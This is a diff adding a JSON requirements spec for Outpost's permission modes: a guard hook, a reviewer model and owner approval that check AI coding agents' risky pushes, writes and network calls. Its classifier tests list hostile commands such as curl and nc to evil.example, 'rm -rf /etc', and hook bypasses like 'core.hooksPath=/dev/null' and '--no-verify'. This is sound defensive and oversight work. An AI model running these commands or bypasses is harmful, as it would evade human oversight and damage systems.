@@ -1,0 +1,413 @@
+{
+  "$schema": "https://agent-fox.dev/schemas/requirements.v3.json",
+  "spec_id": "09",
+  "spec_name": "permission_modes",
+  "schema_version": 3,
+  "requirements": [
+    {
+      "id": "REQ-1",
+      "title": "Modes",
+      "rationale": "The owner decides how much an agent may do unchecked.",
+      "system": "Outpost server",
+      "criteria": [
+        {
+          "id": "REQ-1.1",
+          "pattern": "event_driven",
+          "condition": "a task is created with or without mode, or its owner sends PATCH /api/v1/tasks/{n} with mode",
+          "action": "store the task's mode and answer it in the task view; a new claude-code task without mode is auto and a codex task full",
+          "contract": "the task view holds mode \"auto\" or \"full\"",
+          "check": {
+            "kind": "integration",
+            "setup": [
+              "a servertest server with enginetest.Local and servertest.WithClock(clock); member A owning claude-code task 1 on a git workspace served by gitrepo, and member B"
+            ],
+            "pseudocode": "in internal/guard/mode_test.go, TestMode_Set: POST /api/v1/tasks without mode for claude-code -> mode auto, for codex -> mode full; with mode full for claude-code -> full; PATCH /api/v1/tasks/1 {mode: full} as A -> 200 with mode full; another member -> 404 \"task not found\""
+          }
+        },
+        {
+          "id": "REQ-1.2",
+          "pattern": "unwanted",
+          "condition": "the mode is not auto or full, or auto is asked for a codex task",
+          "action": "refuse the request and change nothing",
+          "contract": "400 \"mode must be auto or full\" or 400 \"auto mode needs claude-code; codex runs in full mode\"",
+          "check": {
+            "kind": "unit",
+            "setup": [
+              "a servertest server with enginetest.Local and servertest.WithClock(clock); member A owning claude-code task 1 on a git workspace served by gitrepo, and member B"
+            ],
+            "pseudocode": "in internal/guard/mode_test.go, TestMode_Rejects: {mode 'safe'} on create and on PATCH -> 400 \"mode must be auto or full\"; {mode auto} on a codex task or a codex create -> 400 \"auto mode needs claude-code; codex runs in full mode\"; assert the mode is unchanged and no task was created; and PATCH /api/v1/tasks/1 {mode: full} with the task's session token -> 403 \"a session cannot change its task's settings\", the mode unchanged"
+          }
+        },
+        {
+          "id": "REQ-1.3",
+          "pattern": "event_driven",
+          "condition": "a turn starts",
+          "action": "record the task's mode as the turn's mode, and judge every guarded action of that turn by it",
+          "check": {
+            "kind": "integration",
+            "setup": [
+              "a servertest server with enginetest.Local and servertest.WithClock(clock); member A owning claude-code task 1 on a git workspace served by gitrepo, and member B"
+            ],
+            "pseudocode": "in internal/guard/mode_test.go, TestMode_AppliesFromNextTurn: a turn whose prompt is 'sleep 2' runs in mode full; during it PATCH /api/v1/tasks/1 {mode: auto} -> 200; assert the running turn's row keeps turn 1 and turn_mode full, and the next turn has turn 2 and turn_mode auto (read with guard.TurnOf(ctx, db, 1)); a guard route call is judged by the turn_mode, which TestGuard_AllowsAtOnce asserts"
+          }
+        }
+      ]
+    },
+    {
+      "id": "REQ-2",
+      "title": "The guard",
+      "rationale": "Every tool call of an auto session has to pass through Outpost before it runs.",
+      "system": "Outpost server",
+      "criteria": [
+        {
+          "id": "REQ-2.1",
+          "pattern": "event_driven",
+          "condition": "a claude-code session starts",
+          "action": "copy Outpost's binary to /outpost/home/.outpost/bin/outpost (mode 0755), start claude with --settings holding a PreToolUse hook for every tool running \"/outpost/home/.outpost/bin/outpost guard\" with timeout 604800, set the repository's core.hooksPath to /outpost/home/.outpost/hooks whose pre-push runs \"/outpost/home/.outpost/bin/outpost guard pre-push\", and give the session OUTPOST_SESSION_URL and OUTPOST_TASK",
+          "contract": "the binary, the hook settings, core.hooksPath and the two variables are in place before the agent's first exec; a copy that fails fails the start with \"guard: <reason>\"",
+          "check": {
+            "kind": "integration",
+            "setup": [
+              "a servertest server with enginetest.Local, the fake agent (which runs the PreToolUse hook of --settings before each simulated `tool <Name> <JSON input>` prompt command and, called as `claude -p ... --output-format json`, acts as the reviewer answering, in the shape of the captured testdata/claude-print.json, the verdict written in $HOME/.fake-reviewer: allow, refuse, garbage, hang or allow-after <duration>), servertest.WithOptions setting GuardBinary to servertest.OutpostBinary(t) (cmd/outpost built once per test binary with -tags e2e_local), ReviewTimeout 1 s, GuardRetryWindow 1 s and GuardRetryEvery 100 ms, GuardPollWait 200 ms, EgressAddr 127.0.0.1:0 and EgressDial sending every host:port to a local TLS server for port 443 and a local HTTP server otherwise, servertest.WithClock(clock); member A owning claude-code task 1 in mode auto on a git workspace served by gitrepo at 127.0.0.1, its hub host, with allowed_hosts [h.example], and member B"
+            ],
+            "pseudocode": "in internal/guard/install_test.go, TestInstall_HookAndBinary: create a claude-code task; wait idle; assert VolumeDir/home/.outpost/bin/outpost exists with mode 0755 and the same SHA-256 as os.Executable() of the server (the test builds it with -o and runs the server through servertest.WithOptions GuardBinary <that path>); the agent's ExecRecord args hold --settings whose JSON is {\"hooks\": {\"PreToolUse\": [{\"matcher\": \"*\", \"hooks\": [{\"type\": \"command\", \"command\": \"/outpost/home/.outpost/bin/outpost guard\", \"timeout\": 604800}]}]}}; core.hooksPath is set by an exec `git config core.hooksPath /outpost/home/.outpost/hooks` (the ExecRecord as given), hooks/pre-push is executable and holds `exec \"$HOME/.outpost/bin/outpost\" guard pre-push \"$@\"`, and $HOME/.outpost/session.env holds OUTPOST_SESSION_URL and OUTPOST_TASK; the agent's Env holds OUTPOST_SESSION_URL and OUTPOST_TASK=1; a binary already present with the same hash is not rewritten; and an Exec that fails the copy -> the task failed with the prefix \"guard: \"; Local's ExecRecords show the binary copy, the hook writes and the git config before the agent's claude exec and after the .agents/setup exec; the claude exec's args hold --setting-sources user in every mode (a task in full too, so a later switch to auto loads no repository settings); the agent's Env holds GIT_CONFIG_COUNT=1, GIT_CONFIG_KEY_0=core.hooksPath and GIT_CONFIG_VALUE_0=/outpost/home/.outpost/hooks, so the repository's .git/config cannot move the hooks; with a previous core.hooksPath .husky holding pre-commit, Outpost's hooks directory holds a pre-commit wrapper exec'ing .husky/pre-commit, and the pre-push hook runs the previous pre-push after the guard; an exec failing the copy (Local.FailExec('outpost/bin', msg)) -> the task failed with the prefix \"guard: \"; a binary whose bin/outpost.sha256 matches is not rewritten"
+          }
+        },
+        {
+          "id": "REQ-2.2",
+          "pattern": "event_driven",
+          "condition": "the guard is run by the hook with a tool call on standard input",
+          "system": "outpost guard",
+          "action": "send the call to POST /api/v1/tasks/{n}/guard with the session token, poll GET /api/v1/tasks/{n}/guard/{id}?wait=60 until it is decided, and print the hook answer {\"hookSpecificOutput\": {\"hookEventName\": \"PreToolUse\", \"permissionDecision\": \"allow\" | \"deny\", \"permissionDecisionReason\": <reason>}}",
+          "contract": "exit code 0 and one JSON line on stdout; a server that does not answer within the retry window (60 s) gives deny \"Outpost could not be reached: <reason>\"; a 401 gives deny \"the session ended\"; another 4xx gives deny with the API's message",
+          "check": {
+            "kind": "integration",
+            "setup": [
+              "a servertest server with enginetest.Local, the fake agent (which runs the PreToolUse hook of --settings before each simulated `tool <Name> <JSON input>` prompt command and, called as `claude -p ... --output-format json`, acts as the reviewer answering, in the shape of the captured testdata/claude-print.json, the verdict written in $HOME/.fake-reviewer: allow, refuse, garbage, hang or allow-after <duration>), servertest.WithOptions setting GuardBinary to servertest.OutpostBinary(t) (cmd/outpost built once per test binary with -tags e2e_local), ReviewTimeout 1 s, GuardRetryWindow 1 s and GuardRetryEvery 100 ms, GuardPollWait 200 ms, EgressAddr 127.0.0.1:0 and EgressDial sending every host:port to a local TLS server for port 443 and a local HTTP server otherwise, servertest.WithClock(clock); member A owning claude-code task 1 in mode auto on a git workspace served by gitrepo at 127.0.0.1, its hub host, with allowed_hosts [h.example], and member B"
+            ],
+            "pseudocode": "in internal/guard/guardcmd_test.go, TestGuardCommand: run `outpost guard` in-process with stdin {hook_event_name: PreToolUse, tool_name: Bash, tool_input: {command: 'ls'}, cwd: /outpost/repo}, OUTPOST_SESSION_URL the servertest server, HOME holding the token -> stdout allow, exit 0, one POST; with {command: 'git push origin main'}, the action held and decided by the test through guard.Decide(ctx, db, id, false, 'a', 'refused by a') after 3 polls of GuardPollWait -> deny with reason \"refused by a\", exit 0; with the server stopped -> deny \"Outpost could not be reached: <reason>\" after GuardRetryWindow (1 s) of retries every GuardRetryEvery (100 ms); a poll answered 401 -> deny \"the session ended\"; one answered 404 -> deny with the envelope's message; the token file rewritten between two polls is read again for the second; the retry and poll settings reach the guard as OUTPOST_GUARD_RETRY_WINDOW, OUTPOST_GUARD_RETRY_EVERY and OUTPOST_GUARD_POLL_WAIT in the agent's Env and session.env"
+          }
+        },
+        {
+          "id": "REQ-2.3",
+          "pattern": "event_driven",
+          "condition": "the turn's mode is full, or the call is not a risky action",
+          "action": "answer {id, kind, state: \"allowed\", by} at once, kind being the call's classified kind (none for a call that is not risky) and by \"mode\" in full or \"rules\" for a call that is not risky, and record nothing",
+          "contract": "201 {id, kind: none|push|network|write, state: \"allowed\", by: \"mode\" | \"rules\"}; no transcript event",
+          "check": {
+            "kind": "integration",
+            "setup": [
+              "a servertest server with enginetest.Local, the fake agent (which runs the PreToolUse hook of --settings before each simulated `tool <Name> <JSON input>` prompt command and, called as `claude -p ... --output-format json`, acts as the reviewer answering, in the shape of the captured testdata/claude-print.json, the verdict written in $HOME/.fake-reviewer: allow, refuse, garbage, hang or allow-after <duration>), servertest.WithOptions setting GuardBinary to servertest.OutpostBinary(t) (cmd/outpost built once per test binary with -tags e2e_local), ReviewTimeout 1 s, GuardRetryWindow 1 s and GuardRetryEvery 100 ms, GuardPollWait 200 ms, EgressAddr 127.0.0.1:0 and EgressDial sending every host:port to a local TLS server for port 443 and a local HTTP server otherwise, servertest.WithClock(clock); member A owning claude-code task 1 in mode auto on a git workspace served by gitrepo at 127.0.0.1, its hub host, with allowed_hosts [h.example], and member B"
+            ],
+            "pseudocode": "in internal/guard/guard_test.go, TestGuard_AllowsAtOnce, a table over {mode full with tool Bash 'git push origin main', a turn started in full whose mode is set to auto during the turn with tool Bash 'git push origin main' (allowed by mode: the turn's mode counts), auto with Bash 'curl https://pypi.org/x' after PATCH allowed_hosts [pypi.org] (kind none), mode auto with tool Bash 'go test ./...', mode auto with tool Write /outpost/repo/a.go}: POST /api/v1/tasks/1/guard with tok -> 201 {id, kind: none, state: allowed, by: rules} for the safe calls and {kind: push, state: allowed, by: mode} for the full-mode call, within 100 ms; assert no guard transcript event and no request"
+          }
+        },
+        {
+          "id": "REQ-2.4",
+          "pattern": "unwanted",
+          "condition": "the guard route is called without the task's session token, without a tool_name, for an unknown action, or with wait not a decimal number of seconds from 0 to 60",
+          "action": "refuse the request",
+          "contract": "403, 400 or 404 with the message of the case",
+          "check": {
+            "kind": "unit",
+            "setup": [
+              "a servertest server with enginetest.Local, the fake agent (which runs the PreToolUse hook of --settings before each simulated `tool <Name> <JSON input>` prompt command and, called as `claude -p ... --output-format json`, acts as the reviewer answering, in the shape of the captured testdata/claude-print.json, the verdict written in $HOME/.fake-reviewer: allow, refuse, garbage, hang or allow-after <duration>), servertest.WithOptions setting GuardBinary to servertest.OutpostBinary(t) (cmd/outpost built once per test binary with -tags e2e_local), ReviewTimeout 1 s, GuardRetryWindow 1 s and GuardRetryEvery 100 ms, GuardPollWait 200 ms, EgressAddr 127.0.0.1:0 and EgressDial sending every host:port to a local TLS server for port 443 and a local HTTP server otherwise, servertest.WithClock(clock); member A owning claude-code task 1 in mode auto on a git workspace served by gitrepo at 127.0.0.1, its hub host, with allowed_hosts [h.example], and member B"
+            ],
+            "pseudocode": "in internal/guard/guard_test.go, TestGuard_Rejects: POST .../guard with A's API key -> 403 \"only a session may ask the guard\"; with task 1's token on task 2 -> 403 \"this token is limited to task 1\"; body without tool_name -> 400 \"tool_name is required\"; GET .../guard/{unknown} -> 404 \"guarded action not found\"; ?wait=61, ?wait=-1 and ?wait=x -> 400 \"wait must be 0 to 60\"; ?wait=0, ?wait=0.2 and ?wait=60 -> 200 (wait is a decimal number of seconds), ?wait=0.2 on an undecided action answering after 200 ms"
+          }
+        }
+      ]
+    },
+    {
+      "id": "REQ-3",
+      "title": "Risky actions",
+      "rationale": "What counts as reaching beyond the task must be decided the same way every time.",
+      "system": "Outpost server",
+      "criteria": [
+        {
+          "id": "REQ-3.1",
+          "pattern": "ubiquitous",
+          "action": "classify a tool call by the fixed rules for push, network and write, given the session's branch, the repository path /outpost/repo and the allowed hosts",
+          "check": {
+            "kind": "unit",
+            "pseudocode": "in internal/guard/classify_test.go, TestClassify_Table: branch outpost/1, allowed {h.example, api.anthropic.com, *.corp.example}: {Bash 'git push origin outpost/1'} -> none; {Bash 'git push'} -> none; {Bash 'git push -f origin HEAD:outpost/1'} -> none; {Bash 'git push origin main'} -> push; {Bash 'git push origin outpost/1 main'} -> push; {Bash 'git push --all'} -> push; {Bash 'git push upstream outpost/1'} -> push; {Bash 'git commit --no-verify -m x'} -> push; {Bash 'cd sub && git push origin HEAD:refs/heads/main'} -> push; {Bash 'curl https://evil.example/x'} -> network evil.example; {Bash 'curl https://h.example/x'} -> none; {Bash 'wget a.corp.example/f'} -> none; {Bash 'git clone https://github.com/x/y'} -> network github.com; {WebFetch url https://docs.example.com} -> network; {WebSearch} -> none; {Write /outpost/repo/a.go} -> none; {Write /tmp/a} -> write; {Edit /outpost/repo/../home/.bashrc} -> write; {Bash 'echo x > /etc/hosts'} -> write; {Bash 'echo x > out.txt'} -> none; {Bash 'cp a ~/b'} -> write; {Bash 'ls > /dev/null'} -> none; {Read /etc/passwd} -> none; each with its summary: a Bash call's command line (cut at 200 characters), \"write <path>\" for an editing tool, \"fetch <url>\" for WebFetch; {Bash 'git push https://evil.example/r HEAD:main'} -> push (push ranks above write, write above network); {Bash 'curl https://evil.example > /etc/x'} -> write; {Bash 'ssh evil.example'}, {Bash 'curl evil.example/x'}, {Bash 'nc evil.example 80'}, {Bash 'scp f evil.example:/x'}, {Bash 'rsync -a x evil.example:/y'}, {Bash 'git fetch https://evil.example/r'} and {Bash 'git ls-remote https://evil.example/r'} -> network evil.example; {Bash 'git push origin outpost/1 --tags'} and {Bash 'git push origin :outpost/1'} -> push; {NotebookEdit notebook_path /etc/x.ipynb} -> write; {Bash 'git -c core.hooksPath=/dev/null push origin main'} and {Bash 'git -C /outpost/repo push origin main'} -> push; {Bash 'python3 get.py https://evil.example/x'} -> network; {Bash 'curl https://api.anthropic.com/v1'} -> none (a default host); {Bash 'rm -rf /etc'}, {Bash 'tee /etc/x'}, {Bash 'chmod 777 ~/.ssh'}, {Bash 'mv a /etc/b'}, {Bash 'mkdir /etc/d'}, {Bash 'touch ~/f'}, {Bash 'ln -s a /etc/l'}, {Bash 'chown x /etc/f'}, {Bash 'install a /etc/b'} -> write; {Bash 'echo x > /dev/stdout'} and {Bash 'echo x 2> /dev/stderr'} -> none; {Write /outpost/repo/.claude/settings.json} -> write; {Write ~/a} -> write /outpost/home/a; {Write /outpost/repo/.git/config} -> write; {Bash 'echo x >> .git/config'} -> write; {Bash 'git config core.hooksPath /dev/null'} -> push; {Bash 'git config --get user.name'} -> none; {Bash 'git -c core.hooksPath=/dev/null push'} -> push; {Bash \"sh -c 'rm -rf /etc/x'\"} -> write; {Bash \"bash -c 'git push origin main'\"} -> push; {Bash 'env A=1 curl https://evil.example'} -> network; {Bash 'xargs rm /etc/x'} -> write; {Bash 'eval \"$X\"'} -> write (a command Outpost cannot read); {Bash 'find / -exec rm {} ;'} -> write; {Bash 'curl -o out.html x.example/y'} -> network x.example; {Bash 'curl https://u:p@h.example:8443/'} -> none (port and userinfo stripped)"
+          }
+        },
+        {
+          "id": "REQ-3.2",
+          "pattern": "ubiquitous",
+          "action": "for any file path of a Write, Edit, MultiEdit or NotebookEdit call, classify it as write exactly when the cleaned path is not /outpost/repo or under it, or is /outpost/repo/.git or /outpost/repo/.claude or under one of them",
+          "check": {
+            "kind": "property",
+            "pseudocode": "in internal/guard/classify_test.go, TestClassify_WritePaths, with rapid: draw a tool among Write, Edit, MultiEdit (file_path) and NotebookEdit (notebook_path) and paths built from segments among {/outpost, repo, .., ., home, a, b, .git, .claude, /tmp}, optionally prefixed by '~/' as the first segment; resolve a path starting with '~/' against /outpost/home and another relative path against /outpost/repo; assert write exactly when filepath.Clean of the absolute path neither equals /outpost/repo nor starts with /outpost/repo/, or equals or starts with /outpost/repo/.git or /outpost/repo/.claude (as a whole segment)"
+          }
+        },
+        {
+          "id": "REQ-3.3",
+          "pattern": "ubiquitous",
+          "action": "for any git push command, classify it as push unless its remote, given as the first positional argument or by --repo, is origin or omitted, it passes none of --all, --mirror, --tags, --follow-tags and --delete, and every refspec it names has a source and the destination refs/heads/<the session's branch>",
+          "check": {
+            "kind": "property",
+            "pseudocode": "in internal/guard/classify_test.go, TestClassify_Pushes, with rapid: draw `git push` with an optional remote among {origin, upstream, a URL}, 0-3 refspecs among {outpost/1, HEAD:outpost/1, +outpost/1, main, HEAD:main, outpost/1:outpost/2, :outpost/1}, optional flags among {-f, --force-with-lease, --all, --tags, --follow-tags, --mirror, --delete, -u, --repo=origin, --repo=upstream, --repo upstream}; assert push exactly as the reference rule says"
+          }
+        },
+        {
+          "id": "REQ-3.4",
+          "pattern": "ubiquitous",
+          "action": "for any host and allowed list, allow the host exactly when it equals an allowed name, ignoring case, or ends with .<domain> for an allowed *.<domain>",
+          "check": {
+            "kind": "property",
+            "pseudocode": "in internal/guard/classify_test.go, TestHosts_Match, with rapid: draw hosts and lists over a small alphabet of labels in mixed case; assert the match equals the reference; and *.corp.example allows a.corp.example and a.b.corp.example but not corp.example; H.Example matches [h.example] and a.CORP.example matches [*.corp.example]"
+          }
+        }
+      ]
+    },
+    {
+      "id": "REQ-4",
+      "title": "The reviewer and the owner",
+      "rationale": "A risky action must be judged quickly by a fresh reviewer and, when it refuses, by a person, never by the agent itself.",
+      "system": "Outpost server",
+      "criteria": [
+        {
+          "id": "REQ-4.1",
+          "pattern": "event_driven",
+          "condition": "a call of an auto turn is classified as a risky action",
+          "action": "hold the action, append a guard event with state held, run the reviewer, and when it answers allow within 60 s mark the action allowed by the reviewer and append a guard event with its reason",
+          "contract": "guard events {id, kind, summary, state: held} then {id, state: allowed, by: \"reviewer\", reason}; the hook answers allow",
+          "check": {
+            "kind": "integration",
+            "setup": [
+              "a servertest server with enginetest.Local, the fake agent (which runs the PreToolUse hook of --settings before each simulated `tool <Name> <JSON input>` prompt command and, called as `claude -p ... --output-format json`, acts as the reviewer answering, in the shape of the captured testdata/claude-print.json, the verdict written in $HOME/.fake-reviewer: allow, refuse, garbage, hang or allow-after <duration>), servertest.WithOptions setting GuardBinary to servertest.OutpostBinary(t) (cmd/outpost built once per test binary with -tags e2e_local), ReviewTimeout 1 s, GuardRetryWindow 1 s and GuardRetryEvery 100 ms, GuardPollWait 200 ms, EgressAddr 127.0.0.1:0 and EgressDial sending every host:port to a local TLS server for port 443 and a local HTTP server otherwise, servertest.WithClock(clock); member A owning claude-code task 1 in mode auto on a git workspace served by gitrepo at 127.0.0.1, its hub host, with allowed_hosts [h.example], and member B"
+            ],
+            "pseudocode": "in internal/guard/review_test.go, TestReview_Allows: $HOME/.fake-reviewer allow; the prompt 'tool Write {\"file_path\":\"/outpost/home/x\",\"content\":\"a\"}'; assert VolumeDir/home/x was written; the transcript holds guard {kind: write, summary: 'write /outpost/home/x', state: held} then guard {state: allowed, by: reviewer, reason}; the reviewer's ExecRecord is `claude -p <prompt> --model <the workspace's reviewer model> --output-format json` as User 1000:1000 in /outpost/home/.outpost/review with HOME /outpost/home and the owner's personal claude-code credential variable and no other session's secrets, and its prompt holds the action, the task's title and its prompt; with ReviewTimeout 1 s, a reviewer 'allow-after 0.9s' allows it and 'allow-after 1.1s' does not; and a server without the option has ReviewTimeout 60 s, GuardRetryWindow 60 s and GuardRetryEvery 5 s; and the reviewer's answer is parsed from the result field of the JSON object in testdata/claude-print.json, captured from the real `claude -p --output-format json` (testdata/README.md records the command and version), whose result text holds the verdict object; and the unit test of guard.InTime(started, answered, 60*time.Second) asserts an answer at 59 s and at 60 s is in time and one at 61 s is late; the reviewer runs with workdir /outpost/home/.outpost/review (an empty directory Outpost creates) and --setting-sources user, so a CLAUDE.md written in /outpost/repo is not read"
+          }
+        },
+        {
+          "id": "REQ-4.2",
+          "pattern": "event_driven",
+          "condition": "the reviewer refuses, gives no {verdict, reason} JSON, or does not answer within 60 s",
+          "action": "create a request to the task's owner of kind confirm with the question \"Allow <kind>: <summary>?\", append a guard event with state asked and the reviewer's reason, and keep the action held",
+          "check": {
+            "kind": "integration",
+            "setup": [
+              "a servertest server with enginetest.Local, the fake agent (which runs the PreToolUse hook of --settings before each simulated `tool <Name> <JSON input>` prompt command and, called as `claude -p ... --output-format json`, acts as the reviewer answering, in the shape of the captured testdata/claude-print.json, the verdict written in $HOME/.fake-reviewer: allow, refuse, garbage, hang or allow-after <duration>), servertest.WithOptions setting GuardBinary to servertest.OutpostBinary(t) (cmd/outpost built once per test binary with -tags e2e_local), ReviewTimeout 1 s, GuardRetryWindow 1 s and GuardRetryEvery 100 ms, GuardPollWait 200 ms, EgressAddr 127.0.0.1:0 and EgressDial sending every host:port to a local TLS server for port 443 and a local HTTP server otherwise, servertest.WithClock(clock); member A owning claude-code task 1 in mode auto on a git workspace served by gitrepo at 127.0.0.1, its hub host, with allowed_hosts [h.example], and member B"
+            ],
+            "pseudocode": "in internal/guard/review_test.go, TestReview_AsksTheOwner, a table over $HOME/.fake-reviewer {refuse -> reason its text; garbage -> reason \"the reviewer gave no verdict\"; hang -> reason \"the reviewer did not answer within 1s\" (the configured ReviewTimeout, 60s by default), asked at the ReviewTimeout of 1 s and not at 0.9 s}: the prompt 'tool Bash {\"command\":\"git push origin main\"}'; assert A's inbox needs_you holds a request {kind: confirm, text: 'Allow push: git push origin main?'}; the transcript holds guard {state: asked, request_id, reason}; the fake agent's turn is still waiting on the hook; the reviewer exec was killed in the hang case; and the unit test of guard.InTime(started, answered, 60*time.Second) asserts an answer at 59 s and at 60 s is in time and one at 61 s is late"
+          }
+        },
+        {
+          "id": "REQ-4.3",
+          "pattern": "event_driven",
+          "condition": "the owner answers the request of a held action",
+          "action": "decide the action by the answer: yes allows it and no refuses it, append a guard event by the answerer, and send no message to the agent",
+          "check": {
+            "kind": "integration",
+            "setup": [
+              "a servertest server with enginetest.Local, the fake agent (which runs the PreToolUse hook of --settings before each simulated `tool <Name> <JSON input>` prompt command and, called as `claude -p ... --output-format json`, acts as the reviewer answering, in the shape of the captured testdata/claude-print.json, the verdict written in $HOME/.fake-reviewer: allow, refuse, garbage, hang or allow-after <duration>), servertest.WithOptions setting GuardBinary to servertest.OutpostBinary(t) (cmd/outpost built once per test binary with -tags e2e_local), ReviewTimeout 1 s, GuardRetryWindow 1 s and GuardRetryEvery 100 ms, GuardPollWait 200 ms, EgressAddr 127.0.0.1:0 and EgressDial sending every host:port to a local TLS server for port 443 and a local HTTP server otherwise, servertest.WithClock(clock); member A owning claude-code task 1 in mode auto on a git workspace served by gitrepo at 127.0.0.1, its hub host, with allowed_hosts [h.example], and member B"
+            ],
+            "pseudocode": "in internal/guard/review_test.go, TestReview_OwnerDecides: as above with refuse; POST /api/v1/requests/{id}/answer {answer: no} as A -> 200; assert the hook answered deny with \"refused by the reviewer: <reason>; refused by a\", the push did not run (the bare remote's main is unchanged), the transcript holds guard {state: refused, by: a}, and no user message 'Answer to ...' was sent; then the same with yes -> the push ran and guard {state: allowed, by: a}; with yes, the push's pre-push check in the same turn is allowed at once without a second action or request; and the agent's tool result for a denied call is the deny reason, the call not run; an allowed push action consumes at most one pre-push check: a second pre-push in the same turn is held again; an allowed 'git commit --no-verify -m x' (a push action that is not a git push) consumes none, so a later pre-push to main is held; an allowed push from an earlier turn consumes none"
+          }
+        },
+        {
+          "id": "REQ-4.4",
+          "pattern": "unwanted",
+          "condition": "the owner has no claude-code account, or the workspace sets no reviewer model",
+          "action": "skip the reviewer and ask the owner, with the reason \"reviewer unavailable: <reason>\"",
+          "contract": "a request to the owner as REQ-4.2 says, with that reason; no reviewer exec",
+          "check": {
+            "kind": "integration",
+            "setup": [
+              "a servertest server with enginetest.Local, the fake agent (which runs the PreToolUse hook of --settings before each simulated `tool <Name> <JSON input>` prompt command and, called as `claude -p ... --output-format json`, acts as the reviewer answering, in the shape of the captured testdata/claude-print.json, the verdict written in $HOME/.fake-reviewer: allow, refuse, garbage, hang or allow-after <duration>), servertest.WithOptions setting GuardBinary to servertest.OutpostBinary(t) (cmd/outpost built once per test binary with -tags e2e_local), ReviewTimeout 1 s, GuardRetryWindow 1 s and GuardRetryEvery 100 ms, GuardPollWait 200 ms, EgressAddr 127.0.0.1:0 and EgressDial sending every host:port to a local TLS server for port 443 and a local HTTP server otherwise, servertest.WithClock(clock); member A owning claude-code task 1 in mode auto on a git workspace served by gitrepo at 127.0.0.1, its hub host, with allowed_hosts [h.example], and member B"
+            ],
+            "pseudocode": "in internal/guard/review_test.go, TestReview_Unavailable: the owner's claude-code account removed after the task started -> the request is created at once with reason \"reviewer unavailable: the owner has no claude-code account\"; a workspace without a reviewer model -> \"reviewer unavailable: the workspace sets no reviewer model\"; and in both cases Local's ExecRecords hold no reviewer exec; with a team claude-code key and no personal account of the owner -> the same reason \"reviewer unavailable: the owner has no claude-code account\"; a reviewer model of provider openai -> \"reviewer unavailable: the reviewer model o3 is not a claude model\""
+          }
+        },
+        {
+          "id": "REQ-4.5",
+          "pattern": "event_driven",
+          "condition": "a task with held actions is archived or fails",
+          "action": "refuse every held action of the task with the reason \"the task ended\", cancel their requests and append their guard events",
+          "check": {
+            "kind": "integration",
+            "setup": [
+              "a servertest server with enginetest.Local, the fake agent (which runs the PreToolUse hook of --settings before each simulated `tool <Name> <JSON input>` prompt command and, called as `claude -p ... --output-format json`, acts as the reviewer answering, in the shape of the captured testdata/claude-print.json, the verdict written in $HOME/.fake-reviewer: allow, refuse, garbage, hang or allow-after <duration>), servertest.WithOptions setting GuardBinary to servertest.OutpostBinary(t) (cmd/outpost built once per test binary with -tags e2e_local), ReviewTimeout 1 s, GuardRetryWindow 1 s and GuardRetryEvery 100 ms, GuardPollWait 200 ms, EgressAddr 127.0.0.1:0 and EgressDial sending every host:port to a local TLS server for port 443 and a local HTTP server otherwise, servertest.WithClock(clock); member A owning claude-code task 1 in mode auto on a git workspace served by gitrepo at 127.0.0.1, its hub host, with allowed_hosts [h.example], and member B"
+            ],
+            "pseudocode": "in internal/guard/review_test.go, TestReview_TaskEnds: a table over {archive the task, the runner failing the task (the engine failing a restart)}: hold a push; end the task -> the action is refused with \"the task ended\" whichever ended first, the task or its agent process, its request cancelled and the guard event appended; a guard polling it receives deny \"the task ended\" (actions are decided before the session token is revoked); when the agent's process ends otherwise (a stop, sleep), the held action is refused with \"the session ended\" and its request cancelled; and after a server restart (servertest's Restart) the held and asked actions found at start are refused with \"the session ended\" and their requests cancelled by guard.RecoverAtStart, after the runner's restart handling"
+          }
+        }
+      ]
+    },
+    {
+      "id": "REQ-5",
+      "title": "Backstops",
+      "rationale": "Pushes and network requests that do not come from a tool call must be checked too.",
+      "system": "Outpost server",
+      "criteria": [
+        {
+          "id": "REQ-5.1",
+          "pattern": "event_driven",
+          "condition": "git runs the pre-push hook in the task's repository",
+          "action": "check each pushed ref like a tool call's push and exit 0 only when every ref is allowed",
+          "contract": "exit code 0 when allowed; exit code 1 with \"outpost: push to <branch> refused\" on standard error otherwise",
+          "check": {
+            "kind": "integration",
+            "setup": [
+              "a servertest server with enginetest.Local, the fake agent (which runs the PreToolUse hook of --settings before each simulated `tool <Name> <JSON input>` prompt command and, called as `claude -p ... --output-format json`, acts as the reviewer answering, in the shape of the captured testdata/claude-print.json, the verdict written in $HOME/.fake-reviewer: allow, refuse, garbage, hang or allow-after <duration>), servertest.WithOptions setting GuardBinary to servertest.OutpostBinary(t) (cmd/outpost built once per test binary with -tags e2e_local), ReviewTimeout 1 s, GuardRetryWindow 1 s and GuardRetryEvery 100 ms, GuardPollWait 200 ms, EgressAddr 127.0.0.1:0 and EgressDial sending every host:port to a local TLS server for port 443 and a local HTTP server otherwise, servertest.WithClock(clock); member A owning claude-code task 1 in mode auto on a git workspace served by gitrepo at 127.0.0.1, its hub host, with allowed_hosts [h.example], and member B"
+            ],
+            "pseudocode": "in internal/guard/prepush_test.go, TestPrePush: in the task's repository a script runs `git push origin HEAD:main` through Bash 'sh push.sh', which the hook rules see as no push; the pre-push hook runs the guard with stdin 'refs/heads/outpost/1 <sha> refs/heads/main <sha>' -> the action is held and asked as REQ-4 says; A answers no -> the hook exits 1 with \"outpost: push to main refused\" and the remote's main is unchanged; a push of outpost/1 to origin exits 0 at once; in mode full every push exits 0; and stdin with two lines, refs/heads/outpost/1 to refs/heads/outpost/1 then refs/heads/x to refs/heads/main, holds one push action whose summary is 'push refs/heads/x to refs/heads/main on origin'; with a previous pre-push that records its arguments and stdin and exits 1, an allowed push gives it git's arguments and the ref lines the guard read, and the hook exits 1; when the guard refuses, the previous hook does not run"
+          }
+        },
+        {
+          "id": "REQ-5.2",
+          "pattern": "event_driven",
+          "condition": "a program of an auto session sends a request through the egress proxy",
+          "action": "let requests to allowed hosts through, and hold a request to any other host for the reviewer for up to 60 s, letting it through on allow and answering 403 otherwise with the request's id, after which the owner's yes allows the host for the task",
+          "contract": "allowed hosts pass; others wait for the reviewer at most 60 s, then pass or answer 403 \"outpost: <host> is not allowed for task <n>; request <id> asks <login>\"",
+          "check": {
+            "kind": "integration",
+            "setup": [
